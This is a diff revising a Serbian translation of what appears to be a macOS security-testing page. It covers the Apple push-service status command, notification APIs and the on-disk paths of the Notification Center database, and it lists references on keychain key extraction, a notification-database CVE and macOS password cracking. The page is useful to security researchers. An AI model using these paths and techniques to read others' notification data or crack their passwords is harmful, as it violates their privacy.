-Takođe je moguće dobiti informacije o daemon-u i vezama pomoću:
+Informacije o demonu i vezama mogu se dobiti i pomoću:
 
 ```bash
 /System/Library/PrivateFrameworks/ApplePushService.framework/apsctl status
 ```
 
-## Obaveštenja korisnika
+## <span class="translation-source-anchor" id="user-notifications"></span>Korisnička obaveštenja
 
-Ovo su obaveštenja koja korisnik treba da vidi na ekranu:
+To su obaveštenja koja bi korisnik trebalo da vidi na ekranu:
 
-- **`CFUserNotification`**: Ovi API-ji omogućavaju prikaz iskačućeg prozora sa porukom na ekranu.
-- **The Bulletin Board**: U iOS-u prikazuje baner koji nestaje i čuva se u Notification Center-u.
-- **`NSUserNotificationCenter`**: Zastarela usluga centra za obaveštenja u macOS-u. U starijim izdanjima baza podataka se obično nalazi u `/var/folders/<user temp>/0/com.apple.notificationcenter/db2/db`; u Sequoia i novijim verzijama premeštena je u `~/Library/Group Containers/group.com.apple.usernoted/db2/db`.
+- **`CFUserNotification`**: Ovi API-ji omogućavaju prikazivanje iskačućeg prozora sa porukom na ekranu.
+- **Tabla obaveštenja**: U iOS-u prikazuje baner koji nestaje i čuva se u Centru za obaveštenja.
+- **`NSUserNotificationCenter`**: Nasleđena usluga Centra za obaveštenja u macOS-u. U starijim izdanjima baza podataka se obično nalazi u `/var/folders/<user temp>/0/com.apple.notificationcenter/db2/db`; u sistemu Sequoia i novijim izdanjima premeštena je u `~/Library/Group Containers/group.com.apple.usernoted/db2/db`.
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [HelpNetSecurity – macOS gcore entitlement omogućio izdvajanje glavnog ključa iz Keychain-a (CVE-2025-24204)](https://www.helpnetsecurity.com/2025/09/04/macos-gcore-vulnerability-cve-2025-24204/)
-- [2] [Apple Platform Security – Zaštita podataka Keychain-a](https://support.apple.com/guide/security/keychain-data-protection-secb0694df1a/web)
-- [3] [Rapid7 – Otkrivanje podataka iz SQLite baze Notification Center-a (CVE-2024-44292 et al.)](https://www.rapid7.com/db/vulnerabilities/apple-osx-notificationcenter-cve-2024-44292/)
-- [4] [9to5Mac – Apple rešava pitanja privatnosti u vezi sa bazom Notification Center-a u macOS Sequoia-i](https://9to5mac.com/2024/09/01/security-bite-apple-addresses-privacy-concerns-around-notification-center-database-in-macos-sequoia/)
+- [1] [HelpNetSecurity – macOS gcore entitlement omogućio izdvajanje glavnog ključa Keychain-a (CVE-2025-24204)](https://www.helpnetsecurity.com/2025/09/04/macos-gcore-vulnerability-cve-2025-24204/)
+- [2] [Apple Platform Security – Zaštita podataka u Keychain-u](https://support.apple.com/guide/security/keychain-data-protection-secb0694df1a/web)
+- [3] [Rapid7 – Otkrivanje podataka SQLite baze Centra za obaveštenja (CVE-2024-44292 и др.)](https://www.rapid7.com/db/vulnerabilities/apple-osx-notificationcenter-cve-2024-44292/)
+- [4] [9to5Mac – Apple rešava pitanja privatnosti u vezi sa bazom podataka Centra za obaveštenja u macOS Sequoia](https://9to5mac.com/2024/09/01/security-bite-apple-addresses-privacy-concerns-around-notification-center-database-in-macos-sequoia/)
 - [5] [SRA Labs – Razbijanje lozinki u macOS-u](https://labs.sra.io/posts/macospasswordcracking)
-- [6] [Hashcat example hashes – macOS v10.8+ (PBKDF2-SHA512)](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [6] [Primeri hash vrednosti za Hashcat – macOS v10.8+ (PBKDF2-SHA512)](https://hashcat.net/wiki/doku.php?id=example_hashes)
 
 {{#include ../../../banners/hacktricks-training.md}}
